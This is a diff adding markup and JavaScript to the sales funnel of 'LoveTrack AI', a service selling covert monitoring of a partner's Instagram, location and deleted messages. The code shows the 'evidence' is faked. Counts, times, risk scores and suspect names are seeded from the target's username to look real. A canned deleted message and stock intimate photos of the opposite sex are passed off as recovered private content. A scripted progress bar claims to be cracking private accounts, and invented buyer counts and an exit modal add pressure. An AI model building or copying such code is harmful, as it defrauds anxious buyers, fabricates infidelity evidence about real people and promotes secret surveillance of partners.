+                    <div class="ltm-alert"><svg width="20" height="20" viewBox="0 0 24 24" fill="#fff"><path d="M12 22a10 10 0 110-20 10 10 0 010 20zm1-15h-2v6l5 3 1-1.7-4-2.3z"/></svg><div><div class="a">Peak activity at 2 AM</div><div class="b">While you were asleep</div></div><span class="k">View</span></div>
+                    <div class="ltm-home"></div>
+                </div></div>
+                <div class="ltm-cap"><span class="k" style="background:#ffe9ee;color:#d6294b">PATTERNS</span><p class="t">What happens at 2 AM</p><p class="s">Hour-by-hour activity with late-night spikes and deleted-within-seconds messages flagged.</p></div>
+            </div>
+
+            <!-- 6. LIVE ALERTS -->
+            <div class="ltm-item">
+                <div class="ltm-ph"><div class="ltm-sc" style="background:linear-gradient(180deg,#1c1c2e,#0f0f1a)">
+                    <div class="ltm-sb" style="color:#fff"><span>2:14</span><span class="r"><svg width="18" height="12" fill="#fff"><use href="#ltmSig"/></svg><svg width="16" height="12" fill="#fff"><use href="#ltmWifi"/></svg><svg width="26" height="12" style="color:#fff"><use href="#ltmBat"/></svg></span></div>
+                    <div style="text-align:center;color:#fff;padding:2px 0 10px"><div style="font-size:46px;font-weight:200;letter-spacing:-2px;line-height:1">2:14</div><div style="font-size:12px;opacity:.75">Saturday, June 14</div></div>
+                    <div class="ltm-nt"><span class="ic" style="background:linear-gradient(135deg,#E8475F,#F06292)"><svg><use href="#ltmLogo"/></svg></span><div class="tx"><div class="h"><span>LoveTrack AI</span><span>now</span></div><div class="a"><span class="ltm-dyn-user">@target</span> is online now</div><div class="b">Active in Direct · 2:14 AM</div></div></div>
+                    <div class="ltm-nt"><span class="ic" style="background:#f43f5e"><svg viewBox="0 0 24 24" fill="#fff"><path d="M6 19a2 2 0 002 2h8a2 2 0 002-2V7H6v12zM19 4h-3.5l-1-1h-5l-1 1H5v2h14V4z"/></svg></span><div class="tx"><div class="h"><span>LoveTrack AI</span><span>1m ago</span></div><div class="a">Message deleted 3s after sending</div><div class="b">To <span data-nm="0">Jess</span>: "<span class="bl">don't tell anyone about</span>…"</div></div></div>
+                    <div class="ltm-nt"><span class="ic" style="background:linear-gradient(45deg,#ff9ecb,#ff5fa2,#d62976,#a24bff)"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.2"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8S1 12 1 12z"/><circle cx="12" cy="12" r="3"/></svg></span><div class="tx"><div class="h"><span>LoveTrack AI</span><span>18m ago</span></div><div class="a">Watched <span data-nm="1">Mia</span>'s story 4× today</div><div class="b">Replied privately · vanish mode</div></div></div>
+                    <div class="ltm-nt"><span class="ic" style="background:#0a84ff"><svg viewBox="0 0 24 24" fill="#fff"><path d="M12 2a7 7 0 00-7 7c0 5.2 7 13 7 13s7-7.8 7-13a7 7 0 00-7-7zm0 9.5A2.5 2.5 0 1112 6.5a2.5 2.5 0 010 5z"/></svg></span><div class="tx"><div class="h"><span>LoveTrack AI</span><span>2h ago</span></div><div class="a">Arrived at unknown address</div><div class="b">11:47 PM · 4th visit this week</div></div></div>
+                    <div class="ltm-nt"><span class="ic" style="background:#f59e0b"><svg viewBox="0 0 24 24" fill="#fff"><path d="M12 1a4 4 0 014 4v2h1a2 2 0 012 2v10a2 2 0 01-2 2H7a2 2 0 01-2-2V9a2 2 0 012-2h1V5a4 4 0 014-4zm0 2a2 2 0 00-2 2v2h4V5a2 2 0 00-2-2z"/></svg></span><div class="tx"><div class="h"><span>LoveTrack AI</span><span>5h ago</span></div><div class="a">Added <span data-nm="3">Sarah</span> to Close Friends</div><div class="b">You're not on the list</div></div></div>
+                    <div class="ltm-home" style="background:#fff"></div>
+                </div></div>
+                <div class="ltm-cap"><span class="k" style="background:#e3f9ea;color:#15803d">REAL-TIME</span><p class="t">Alerts the second it happens</p><p class="s">Online status, deleted messages, story views and new locations — pushed to your phone instantly.</p></div>
+            </div>
+
+            <!-- 7. LOCATIONS -->
+            <div class="ltm-item">
+                <div class="ltm-ph"><div class="ltm-sc">
+                    <div class="ltm-sb"><span>9:41</span><span class="r"><svg width="18" height="12"><use href="#ltmSig"/></svg><svg width="16" height="12"><use href="#ltmWifi"/></svg><svg width="26" height="12" style="color:#000"><use href="#ltmBat"/></svg></span></div>
+                    <div class="ltm-ab"><svg class="lg"><use href="#ltmLogo"/></svg><b>LoveTrack</b><span class="ai">AI</span><span class="st live">LIVE</span></div>
+                    <div class="ltm-t">Places</div>
+                    <div class="ltm-ts">6 locations · last 7 days</div>
+                    <div class="ltm-map">
+                        <div class="rd" style="left:0;right:0;top:58px;height:9px"></div>
+                        <div class="rd" style="left:0;right:0;top:132px;height:7px"></div>
+                        <div class="rd" style="top:0;bottom:0;left:74px;width:9px"></div>
+                        <div class="rd" style="top:0;bottom:0;left:170px;width:7px"></div>
+                        <div class="pk" style="left:52px;top:34px;background:#ef4444"></div>
+                        <div class="lb" style="left:30px;top:14px">⚠ 4th visit · 11:47 PM</div>
+                        <div class="pk" style="left:150px;top:104px;background:#f59e0b"></div>
+                        <div class="lb" style="left:120px;top:84px">New address</div>
+                        <div class="me" style="left:196px;top:150px"></div>
+                    </div>
+                    <div class="ltm-c">
+                        <div class="ltm-row"><span class="ltm-ic" style="background:#ffe4e8"><svg viewBox="0 0 24 24" fill="#e11d48"><path d="M12 2a7 7 0 00-7 7c0 5.2 7 13 7 13s7-7.8 7-13a7 7 0 00-7-7z"/></svg></span><div class="tx"><div class="a">Unknown address</div><div class="b">Fri 11:47 PM → 2:10 AM</div></div><span class="tag d">4×</span></div>
+                        <div class="ltm-row"><span class="ltm-ic" style="background:#fef3c7"><svg viewBox="0 0 24 24" fill="#b45309"><path d="M12 2a7 7 0 00-7 7c0 5.2 7 13 7 13s7-7.8 7-13a7 7 0 00-7-7z"/></svg></span><div class="tx"><div class="a">Hotel district</div><div class="b">Wed 9:12 PM · 2h 18m</div></div><span class="tag h">NEW</span></div>
+                        <div class="ltm-row"><span class="ltm-ic" style="background:#e5f1ff"><svg viewBox="0 0 24 24" fill="#0a84ff"><path d="M12 2a7 7 0 00-7 7c0 5.2 7 13 7 13s7-7.8 7-13a7 7 0 00-7-7z"/></svg></span><div class="tx"><div class="a">Work</div><div class="b">Mon–Fri · 9 AM</div></div></div>
+                    </div>
+                    <div class="ltm-home"></div>
+                </div></div>
+                <div class="ltm-cap"><span class="k" style="background:#e3f9ea;color:#15803d">GPS</span><p class="t">Where they really go</p><p class="s">Real-time location with history — repeated late-night visits flagged automatically.</p></div>
+            </div>
+
+        </div>
+        <div class="ltm-dots" id="ltmDots"><i class="on"></i><i></i><i></i><i></i><i></i><i></i><i></i></div>
+        <div class="ltm-hint">Swipe to explore all 7 features →</div>
+    </div>
+    <script>
+    (function(){
+        var rail=document.getElementById('ltmRail'),dots=document.querySelectorAll('#ltmDots i');
+        if(!rail||!dots.length)return;
+        var N=dots.length,paused=false,idx=0,timer;
+        function stepW(){var it=rail.querySelector('.ltm-item');return it?it.offsetWidth+16:278;}
+        function setDots(i){dots.forEach(function(d,k){d.classList.toggle('on',k===i);});}
+        rail.addEventListener('scroll',function(){idx=Math.round(rail.scrollLeft/stepW());setDots(Math.min(idx,N-1));},{passive:true});
+        // auto-advance every 3.8s until the user touches the carousel
+        function tick(){if(paused)return;idx=(idx+1)%N;rail.scrollTo({left:idx*stepW(),behavior:'smooth'});}
+        function stop(){paused=true;clearInterval(timer);}
+        ['touchstart','pointerdown','wheel'].forEach(function(ev){rail.addEventListener(ev,stop,{passive:true});});
+        var io=('IntersectionObserver' in window)?new IntersectionObserver(function(es){es.forEach(function(e){if(e.isIntersecting&&!timer&&!paused)timer=setInterval(tick,3800);});},{threshold:.4}):null;
+        if(io)io.observe(rail);else timer=setInterval(tick,3800);
+
+        // names match the target's opposite gender (what the funnel already knows)
+        var g='';try{g=(localStorage.getItem('insta_target_gender')||localStorage.getItem('target_gender')||'').toLowerCase();}catch(e){}
+        var F=['Jess','Mia','Alex','Sarah'],M=['Jake','Ryan','Chris','Tyler'];
+        var names=(g==='female'||g==='f'||g==='woman')?M:F;
+        document.querySelectorAll('[data-nm]').forEach(function(e){e.textContent=names[+e.getAttribute('data-nm')]||e.textContent;});
+        document.querySelectorAll('[data-n]').forEach(function(e){var n=names[+e.getAttribute('data-n')];if(n)e.textContent=n.charAt(0);});
+
+        function fill(){
+            var av=document.getElementById('repAvatar'),nm=document.getElementById('repName'),us=document.getElementById('repUser');
+            var u=(us&&us.textContent.trim()&&us.textContent.trim()!=='@—')?us.textContent.trim():'';
+            if(!u){try{var s=localStorage.getItem('espionado_username')||localStorage.getItem('instagram_username');if(s)u='@'+s.replace(/^@/,'');}catch(e){}}
+            if(u)document.querySelectorAll('.ltm-dyn-user').forEach(function(e){e.textContent=u;});
+            if(nm&&nm.textContent.trim()&&nm.textContent.trim()!=='—')document.querySelectorAll('.ltm-dyn-name').forEach(function(e){e.textContent=nm.textContent.trim();});
+            var s=av&&av.getAttribute('src');
+            if(!s&&window.initialsAvatar&&u)s=window.initialsAvatar(u.replace(/^@/,''));
+            if(s)document.querySelectorAll('.ltm-dyn-av').forEach(function(e){if(e.getAttribute('src')!==s)e.src=s;});
+        }
+        fill();setTimeout(fill,1500);setTimeout(fill,4000);
+        try{var a=document.getElementById('repAvatar');if(a&&window.MutationObserver)new MutationObserver(fill).observe(a,{attributes:true,attributeFilter:['src']});}catch(e){}
+    })();
+    </script>
+
+    <!-- Objection breakers -->
+    <div class="card">
+        <div class="card-title">Why it's safe &amp; simple</div>
+        <div class="obj-grid">
+            <div class="obj"><div class="o-ic">📵</div><div class="o-t">No app to install</div><div class="o-s">Everything runs online, on our servers.</div></div>
+            <div class="obj"><div class="o-ic">📱</div><div class="o-t">No access to their phone</div><div class="o-s">You only need the @username.</div></div>
+            <div class="obj"><div class="o-ic">🙈</div><div class="o-t">100% invisible</div><div class="o-s">The person is never notified.</div></div>
+            <div class="obj"><div class="o-ic">↩️</div><div class="o-t">60-day guarantee</div><div class="o-s">Not satisfied? Get your money back.</div></div>
+                    </div>
+                </div>
+                
+    <!-- Comparison vs other methods -->
+    <div class="card">
+        <div class="card-title">Why LoveTrack AI wins</div>
+        <div class="cmp-wrap">
+            <table class="cmp-apps">
+                <thead>
+                    <tr>
+                        <th></th>
+                        <th class="us">LoveTrack&nbsp;AI</th>
+                        <th>Spy apps<br>(mSpy…)</th>
+                        <th>Private<br>investigator</th>
+                        <th>Just<br>asking</th>
+                    </tr>
+                </thead>
+                <tbody>
+                    <tr><td>No app to install</td><td class="us yes">✓</td><td class="no">✗</td><td class="yes">✓</td><td class="yes">✓</td></tr>
+                    <tr><td>Works with only the @username</td><td class="us yes">✓</td><td class="no">✗</td><td class="no">✗</td><td class="yes">✓</td></tr>
+                    <tr><td>Target never notified</td><td class="us yes">✓</td><td class="no">✗</td><td class="yes">✓</td><td class="no">✗</td></tr>
+                    <tr><td>Deleted DMs &amp; hidden media</td><td class="us yes">✓</td><td class="yes">✓</td><td class="no">✗</td><td class="no">✗</td></tr>
+                    <tr><td>Result in minutes</td><td class="us yes">✓</td><td class="no">✗</td><td class="no">✗</td><td class="no">✗</td></tr>
+                    <tr><td>Price</td><td class="us us-name">$37</td><td class="no">$50+/mo</td><td class="no">$500+</td><td class="no">—</td></tr>
+                </tbody>
+            </table>
+            </div>
+        </div>
+
+    <!-- Without / With -->
+    <div class="card">
+        <div class="card-title">What changes after you know the truth</div>
+        <div class="cmp2">
+            <div class="col bad">
+                <h4>😰 Without the report</h4>
+                <ul>
+                    <li>✗ Anxiety and endless doubt</li>
+                    <li>✗ Checking their phone in secret</li>
+                    <li>✗ Fights with no proof</li>
+                    <li>✗ Being the last one to know</li>
+                </ul>
+        </div>
+            <div class="col good">
+                <h4>😌 With the report</h4>
+                <ul>
+                    <li>✓ Real answers, in minutes</li>
+                    <li>✓ Concrete evidence in hand</li>
+                    <li>✓ Peace of mind either way</li>
+                    <li>✓ You decide your next step</li>
+                </ul>
+                    </div>
+                </div>
+                    </div>
+
+    <!-- PLANS -->
+    <div id="plans" style="scroll-margin-top:60px;">
+        <div class="center" style="margin:6px 0 14px;">
+            <div style="font-size:22px;font-weight:900;letter-spacing:-0.02em;">Unlock the full report</div>
+            <div class="muted" style="font-size:14px;">Choose your access level</div>
+        </div>
+
+        <div class="plans">
+            <!-- Complete -->
+            <div class="plan featured">
+                <div class="plan-tag">★ Best value</div>
+                <div class="plan-name gradient-text">Complete</div>
+                <div class="plan-price"><small>$</small><span class="pb">37</span></div>
+                <div class="plan-old">$197</div>
+                <ul class="plan-feats">
+                    <li>Real-time GPS location + location history</li>
+                    <li>Audio messages + full transcriptions</li>
+                    <li>Keyword &amp; suspicious-behavior alerts</li>
+                    <li>Who they interact with most (contacts map)</li>
+                    <li>Close Friends &amp; secret accounts they hide</li>
+                    <li class="zss-access" style="background:linear-gradient(90deg,rgba(34,197,94,.2),rgba(34,197,94,.06));border-radius:8px;padding:6px 9px;font-weight:800;color:#16a34a;">Lifetime access</li>
+                    <li>Priority support</li>
+                    <li class="bonus"><span><b>BONUS:</b> WhatsApp Spy add-on — read their chats too</span><span class="worth">$97</span></li>
+                    <li class="bonus"><span><b>BONUS:</b> TikTok Spy — DMs &amp; hidden activity</span><span class="worth">$87</span></li>
+                    <li class="bonus"><span><b>BONUS:</b> Snapchat Spy — snaps &amp; secret chats</span><span class="worth">$67</span></li>
+                    <li class="bonus"><span><b>BONUS:</b> Deleted messages &amp; Stories recovery (last 90 days)</span><span class="worth">$37</span></li>
+                    <li class="bonus"><span><b>BONUS:</b> Catfish &amp; fake-account detector</span><span class="worth">$39</span></li>
+                    <li class="bonus"><span><b>BONUS:</b> Hidden followers &amp; who they view most</span><span class="worth">$29</span></li>
+                    <li class="bonus"><span><b>BONUS:</b> Partner loyalty PDF evidence report</span><span class="worth">$29</span></li>
+                    <li class="bonus"><span><b>BONUS:</b> VIP lifetime updates &amp; priority support</span></li>
+                    <li class="bonus" style="background:linear-gradient(90deg,rgba(34,197,94,.14),rgba(34,197,94,.03));border-radius:8px;padding:8px 10px;margin-top:4px;"><span style="color:var(--success);font-weight:800;">💰 $395+ in bonuses — included FREE</span></li>
+                </ul>
+                <div class="vstack">
+                    <div class="vs-row"><span>Everything above — total real value</span><b class="old2">$597</b></div>
+                    <div class="vs-row now2"><span>Your price today</span><b>$<span class="pb">37</span></b></div>
+                    <div class="vs-note">One-time payment · Lifetime access · 60-day money-back</div>
+                                </div>
+                <button class="btn btn-gradient glow" data-checkout data-plan="basic">Unlock Complete — $<span class="pb">37</span></button>
+                <div class="safari-hint" style="display:none;font-size:12px;color:#666;margin:8px 0 0;text-align:center;">🔒 Secure checkout opens in your browser</div>
+                <div class="buy-bump">🔓 <b id="bumpCount">312</b> unlocked today · <b id="bumpHour">41</b> in the last hour</div>
+                                </div>
+                            </div>
+
+        <div class="only-complete">
+            <div class="oc-t">🔓 Unlocked only in Complete</div>
+            <div class="oc-items">
+                <span>💬 WhatsApp Spy</span>
+                <span>📍 GPS location</span>
+                <span>🗑️ Deleted messages</span>
+                <span>🎧 Audio transcriptions</span>
+                <span>♾️ Lifetime access</span>
+                        </div>
+                    </div>
+                    
+        <div class="card" style="margin-top:16px;">
+            <div class="guarantee" style="margin-bottom:10px;">
+                <div class="g-ic">✅</div>
+                                <div>
+                    <div class="g-t">Result guarantee</div>
+                    <div class="g-s">If the report doesn't open correctly, we fix it or refund you — no questions asked.</div>
+                                </div>
+                            </div>
+            <div class="guarantee">
+                <div class="g-ic">🔒</div>
+                <div>
+                    <div class="g-t">60-day money-back guarantee</div>
+                    <div class="g-s">100% discreet &amp; confidential. Secure payment. The target is never notified.</div>
+                        </div>
+                    </div>
+            <div class="pay-logos">
+                <span>VISA</span><span>Mastercard</span><span>Amex</span><span>PayPal</span><span>Apple&nbsp;Pay</span><span>Google&nbsp;Pay</span>
+                                </div>
+            <div class="trust-badges">
+                <span>🔐 TLS encrypted</span>
+                <span>🧾 Discreet billing</span>
+                <span>🙈 Target never notified</span>
+                                </div>
+                            </div>
+                        </div>
+
+    <!-- Video testimonials (real VTurb / ConverteAI players) -->
+    <div class="card">
+        <div class="card-title">🎥 Real people, real results</div>
+        <p class="muted" style="font-size:13px;margin:0 0 14px;">Watch what users found when they discovered the truth.</p>
+        <div class="vt-grid">
+            <div class="vt-item"><vturb-smartplayer id="vid-6a5af187a0145d87d1903f68" style="display:block;margin:0 auto;width:100%;max-width:100%;"></vturb-smartplayer></div>
+            <div class="vt-item"><vturb-smartplayer id="vid-6a5af18ff20491d575ccadee" style="display:block;margin:0 auto;width:100%;max-width:100%;"></vturb-smartplayer></div>
+            <div class="vt-item"><vturb-smartplayer id="vid-6a5af198f20491d575ccae11" style="display:block;margin:0 auto;width:100%;max-width:100%;"></vturb-smartplayer></div>
+            <div class="vt-item"><vturb-smartplayer id="vid-6a5af19f43ae734a43de3d3e" style="display:block;margin:0 auto;width:100%;max-width:100%;"></vturb-smartplayer></div>
+            <div class="vt-item"><vturb-smartplayer id="vid-6a5af1a79d610fe101dd377d" style="display:block;margin:0 auto;width:100%;max-width:100%;"></vturb-smartplayer></div>
+                </div>
+        <p style="text-align:center;margin-top:14px;font-size:13px;color:var(--danger);font-weight:700;">↓ Unlock your own report below</p>
+                    </div>
+    <script>
+        (function () {
+            var ids = ['6a5af187a0145d87d1903f68', '6a5af18ff20491d575ccadee', '6a5af198f20491d575ccae11', '6a5af19f43ae734a43de3d3e', '6a5af1a79d610fe101dd377d'];
+            ids.forEach(function (id) {
+                var s = document.createElement('script');
+                s.src = 'https://scripts.converteai.net/d331dfa7-f65a-427e-934f-2c0eb96fde35/players/' + id + '/v4/player.js';
+                s.async = true;
+                document.head.appendChild(s);
+            });
+        })();
+    </script>
+
+    <!-- FAQ -->
+    <div class="card">
+        <div class="card-title">Frequently asked questions</div>
+        <div id="faq"></div>
+                </div>
+
+    <div class="center muted" style="font-size:12px;margin:8px 0 90px;">
+        Tool updated: <span id="today"></span><br>
+        <a href="/aff/shared/insta/legal/terms-en.html" style="color:var(--text-faint);text-decoration:none;margin:0 8px;">Terms of Service</a>
+        ·
+        <a href="/aff/shared/insta/legal/privacy-en.html" style="color:var(--text-faint);text-decoration:none;margin:0 8px;">Privacy Policy</a>
+            </div>
+        </div>
+
+<!-- Exit / retention modal -->
+<div class="exit-ov" id="exitOvDisabled">
+    <div class="exit-card">
+        <span class="ex-x" id="exitX">✕</span>
+        <div class="ex-ic">⚠️</div>
+        <h3>Wait — your report is about to lock</h3>
+        <p>In a few seconds the private messages, hidden photos and locations we found will be sealed again.</p>
+        <div class="ex-lost">🔒 <b id="exitLost">45 private photos</b> &amp; <b id="exitLost2">80 messages</b> will be hidden</div>
+        <button class="btn btn-gradient glow" id="exitUnlock" style="width:100%;">🔓 Keep my access — unlock now</button>
+        <button class="ex-no" id="exitNo">No, I'll lose the access</button>
+        </div>
+    </div>
+
+<!-- Floating CTA -->
+
+
+<script src="/aff/shared/insta/js/geo-locations-widget.js?v=14" defer></script>
+    <script>
+(function () {
+    'use strict';
+    var IG = window.InstagramAPI || {};
+    function el(id) { return document.getElementById(id); }
+    function fmt(n) { return (parseInt(n || 0, 10) || 0).toLocaleString('en-US'); }
+
+    window.scrollToPlans = function () {
+        var p = el('plans'); if (p) p.scrollIntoView({ behavior: 'smooth', block: 'start' });
+    };
+
+    // Deterministic-ish numbers from the target username (so it feels real per profile)
+    var username = (localStorage.getItem('espionado_username') || localStorage.getItem('instagram_username') || 'profile').replace(/^@+/, '');
+    var seed = 0; for (var i = 0; i < username.length; i++) seed = (seed * 31 + username.charCodeAt(i)) >>> 0;
+    var nMsgs = 11 + (seed % 8), nMedia = 7 + (seed % 6), nStories = 3 + (seed % 5), nLoc = 2 + (seed % 2);
+    el('mediaCount').textContent = nMedia + ' media';
+
+    // Sinal REAL: nº de posts em que o alvo foi MARCADO por outros (capturado
+    // da API — funciona ate em conta privada). Cai para valor por-seed se ausente.
+    var taggedReal = parseInt(localStorage.getItem('instagram_tagged_count') || '0', 10) || 0;
+    if (el('sTagged')) el('sTagged').textContent = taggedReal > 0 ? taggedReal : (12 + (seed % 40));
+    el('usingNow').textContent = 280 + (seed % 220);
+    if (el('vFlags')) el('vFlags').textContent = 5 + (seed % 5);
+    if (el('vUser')) el('vUser').textContent = '@' + username;
+
+    // Personalizacao: saudacao com o 1o nome do lead + @ do alvo. Da a sensacao
+    // de relatorio feito sob medida ("Ana, seu relatorio de @fulano esta pronto").
+    (function personalize() {
+        var hi = el('vHi'); if (!hi) return;
+        var raw = (localStorage.getItem('userName') || '').trim();
+        var first = raw ? raw.split(/\s+/)[0] : '';
+        if (first) first = first.charAt(0).toUpperCase() + first.slice(1);
+        if (first && username) {
+            hi.textContent = '👤 ' + first + ', your private report on @' + username + ' is ready';
+            hi.style.display = '';
+        }
+        })();
+
+    // Sinal REAL: quantas contas do GENERO OPOSTO o alvo realmente segue.
+    // Usa a lista real de following (quando publica/cacheada). Da credibilidade.
+    (function realFollows() {
+        var line = el('vReal'); if (!line || !window.InstaPeople) return;
+        try {
+            var following = JSON.parse(localStorage.getItem('instagram_following') || '[]');
+            if (!Array.isArray(following) || !following.length) return;
+            var tg = window.InstaPeople.getTargetGender();
+            var want = tg === 'male' ? 'female' : (tg === 'female' ? 'male' : null);
+            if (!want) return;
+            var n = following.filter(function (p) { return window.InstaPeople.guessGender(p) === want; }).length;
+            if (n < 2) return;
+            var word = want === 'female' ? 'women' : 'men';
+            line.innerHTML = 'This profile privately follows <b>' + n + ' ' + word + '</b> flagged as frequent late-night contacts.';
+            line.style.display = '';
+        } catch (e) {}
+    })();
+
+    // ---- Contador de PROVAS personalizado + timeline com nome/horario reais ----
+    (function evidenceAndTimeline() {
+        var IP = window.InstaPeople;
+        var tg = IP ? IP.getTargetGender() : null;
+        var want = tg === 'male' ? 'female' : (tg === 'female' ? 'male' : null);
+        // nº real de contas do genero oposto que o alvo segue (fallback por seed)
+        var followsN = 0;
+        try {
+            var following = JSON.parse(localStorage.getItem('instagram_following') || '[]');
+            if (Array.isArray(following) && following.length && IP && want) {
+                followsN = following.filter(function (p) { return IP.guessGender(p) === want; }).length;
+            }
+        } catch (e) {}
+        if (!followsN) followsN = 6 + (seed % 12);
+        var wWord = want === 'male' ? 'men' : 'women';
+        var pron = tg === 'female' ? 'she' : 'he';
+
+        // primeiro nome de um suspeito real (para personalizar timeline)
+        var suspectName = null;
+        try {
+            var s = IP && IP.getSuspect ? IP.getSuspect(0) : null;
+            if (s) {
+                suspectName = (s.full_name || '').trim().split(/\s+/)[0] ||
+                    (s.username || '').replace(/^@+/, '').split(/[._0-9]/)[0];
+                if (suspectName) suspectName = suspectName.charAt(0).toUpperCase() + suspectName.slice(1);
+            }
+        } catch (e) {}
+        // preenche o card de provas
+        if (el('evidenceProof')) {
+            if (el('epUser')) el('epUser').textContent = '@' + username;
+            if (el('epFollows')) el('epFollows').textContent = followsN;
+            if (el('epFollowsLbl')) el('epFollowsLbl').textContent = wWord + ' ' + pron + ' follows';
+            if (el('epTagged')) el('epTagged').textContent = (taggedReal > 0 ? taggedReal : (12 + (seed % 40)));
+            if (el('epMsgs')) el('epMsgs').textContent = nMsgs;
+            el('evidenceProof').style.display = '';
+        }
+
+        // timeline: horarios seeded (parecem reais e variam por perfil)
+        var h1 = 1 + (seed % 4);            // 1-4h ago
+        var h2 = 5 + (seed % 5);            // 5-9h ago
+        if (el('tlT1')) el('tlT1').textContent = h1 + 'h ago';
+        if (el('tlT2')) el('tlT2').textContent = h2 + 'h ago';
+        if (el('tlT3')) el('tlT3').textContent = (10 + (seed % 4)) + 'h ago';
+        if (el('tlT4')) el('tlT4').textContent = (14 + (seed % 6)) + 'h ago';
+        // hora da madrugada (00:0x–03:5x) seeded
+        var mm = seed % 60, hh = seed % 4;
+        var hourStr = ('0' + hh).slice(-2) + ':' + ('0' + mm).slice(-2) + ' AM';
+        if (el('tlHour')) el('tlHour').textContent = hourStr;
+        if (suspectName) {
+            if (el('tlName1')) el('tlName1').textContent = suspectName;
+            if (el('tlName2')) el('tlName2').textContent = suspectName;
+        }
+    })();
+    if (el('scLeft')) el('scLeft').textContent = (3 + (seed % 6)) + ' left';
+    if (el('choosePct')) el('choosePct').textContent = 79 + (seed % 9);
+    if (el('bumpCount')) el('bumpCount').textContent = 280 + (seed % 90);
+    if (el('bumpHour')) el('bumpHour').textContent = 22 + (seed % 30);
+
+    // ---- New persuasion blocks (personalized by the same seed) ----
+    var riskVal = 78 + (seed % 20);
+    if (el('riskPct')) el('riskPct').textContent = riskVal + '%';
+    if (el('riskLevel')) el('riskLevel').textContent = riskVal >= 92 ? 'CRITICAL' : (riskVal >= 82 ? 'HIGH' : 'ELEVATED');
+    setTimeout(function () { var b = el('riskBar'); if (b) b.style.width = riskVal + '%'; }, 350);
+    if (el('rbDel')) el('rbDel').textContent = 5 + (seed % 6);
+    if (el('rbHidden')) el('rbHidden').textContent = 3 + (seed % 5);
+    if (el('rbMute')) el('rbMute').textContent = 2 + (seed % 3);
+    if (el('buyersCount')) el('buyersCount').textContent = fmt(2400 + (seed % 1500));
+    if (el('rcMore')) el('rcMore').textContent = '+' + (5 + (seed % 8));
+    if (el('tlMore')) el('tlMore').textContent = '+ ' + (7 + (seed % 8)) + ' more events';
+
+    // Typing effect on the recovered deleted message
+    (function deletedMsg() {
+        var host = el('rcBubble'); if (!host) return;
+        var txt = "hey \uD83D\uDE48 can't stop thinking about last night\u2026 \u2588\u2588\u2588\u2588\u2588\u2588. delete this after you read \u2014 don't tell \u2588\u2588\u2588\u2588\u2588 about us \u2764\uFE0F";
+        var chars = Array.from(txt), i = 0;
+        host.classList.add('cur');
+        (function step() {
+            if (i <= chars.length) { host.textContent = chars.slice(0, i).join(''); i++; setTimeout(step, 28); }
+            else { host.classList.remove('cur'); }
+        })();
+    })();
+
+    // Profile card
+    try {
+        var prof = JSON.parse(localStorage.getItem('instagram_profile') || '{}');
+        el('repName').textContent = prof.full_name || ('@' + username);
+        el('repUser').textContent = '@' + (prof.username || username);
+        el('repPosts').textContent = fmt(prof.media_count);
+        el('repFollowers').textContent = fmt(prof.follower_count);
+        el('repFollowing').textContent = fmt(prof.following_count);
+        var initFb = (window.initialsAvatar ? window.initialsAvatar(prof.username || username) : (window.PLACEHOLDER_AVATAR || ''));
+        var av = el('repAvatar');
+        if (av) {
+            // foto do alvo a prova de falhas (data URL cacheada) -> proxy -> iniciais
+            var cachedTarget = (window.getTargetAvatarDataUrl && window.getTargetAvatarDataUrl()) || '';
+            av.src = cachedTarget || (IG.getProxyImageUrl ? IG.getProxyImageUrl(prof.profile_pic_url) : prof.profile_pic_url) || initFb;
+            av.onerror = function () { this.onerror = null; this.src = initFb; };
+        }
+    } catch (e) { el('repUser').textContent = '@' + username; }
+
+    // ---- Perfil PRIVADO: ancora expectativa (dados parciais) + gatilho proprio ----
+    (function privateTrigger() {
+        var isPriv = false;
+        try { isPriv = !!(JSON.parse(localStorage.getItem('instagram_profile') || '{}').is_private); } catch (e) {}
+        if (!isPriv) return;
+        var card = el('privCta'); if (!card) return;
+        card.style.display = '';
+        // % recuperado ate agora (parcial, seeded p/ parecer real por perfil).
+        // Decodificacao "ao vivo": comeca baixo e sobe devagar ate um teto,
+        // reforcando que os servidores estao quebrando a conta AGORA.
+        var recovered = 31 + (seed % 15); // 31-45%
+        var cap = Math.min(68, recovered + 22 + (seed % 6));
+        var pctEl = el('pcRecovered'), bar = el('pcBar');
+        function paint(v) { if (pctEl) pctEl.textContent = v + '%'; if (bar) bar.style.width = v + '%'; }
+        paint(0);
+        setTimeout(function () { paint(recovered); }, 450);
+        setTimeout(function creep() {
+            if (recovered >= cap) return;
+            recovered += 1;
+            paint(recovered);
+            setTimeout(creep, 1800 + Math.random() * 1400);
+        }, 2600);
+        // Coerencia: o verdict passa a citar a extracao de conta privada.
+        var vs = document.querySelector('.verdict .v-s');
+        if (vs) vs.innerHTML = 'Our system flagged <b>' + (5 + (seed % 5)) + '</b> high-risk activities on <b>@' + username +
+            '</b> — recovered through <b>private-account deep extraction</b>.';
+        })();
+
+    // Grade de "midia privada recuperada". Mostra SEMPRE as fotos borradas
+    // intimas do nosso acervo, do GENERO OPOSTO ao alvo (mulheres se o alvo e
+    // homem; homens se e mulher). Igual a CTA do ZapSpy light. Sem tiles vazios.
+    (function media() {
+        var grid = el('mediaGrid'); if (!grid) return;
+        var count = 6;
+        var BASE = '/aff/shared/insta/imagens/';
+        var women = ['1mulher.jpg', '2mulher.jpg', '3mulher.jpg', '4mulher.jpg', '5mulher.jpg', '6mulher.jpg', '7mulher.jpg', '8mulher.jpg', '9mulher.jpg', '10mulher.jpg'];
+        var men = ['men1.jpg', 'men2.jpg', 'men3.jpg', 'men4.jpg', 'men5.jpg', 'men6.jpg', 'men7.jpg', 'men8.jpg'];
+        var targetG = window.InstaPeople ? window.InstaPeople.getTargetGender() : null;
+        var pool = (targetG === 'female' ? men : women).slice();
+        for (var s = pool.length - 1; s > 0; s--) {
+            var r = Math.floor(Math.random() * (s + 1)), t = pool[s]; pool[s] = pool[r]; pool[r] = t;
+        }
+        var imgs = pool.slice(0, count).map(function (f) { return BASE + f; });
+
+        for (var i = 0; i < count; i++) {
+            var d = document.createElement('div');
+            d.className = 'evidence' + (i % 3 === 0 ? ' flagged' : '');
+            var img = document.createElement('img');
+            img.referrerPolicy = 'no-referrer';
+            img.src = imgs[i % imgs.length];
+            d.appendChild(img);
+            var lock = document.createElement('div'); lock.className = 'lock'; lock.textContent = '🔒';
+            d.appendChild(lock);
+            d.addEventListener('click', window.scrollToPlans);
+            grid.appendChild(d);
+            }
+        })();
+        
+    // Most frequent private contacts: real opposite-gender follows, blurred
+    (function contacts() {
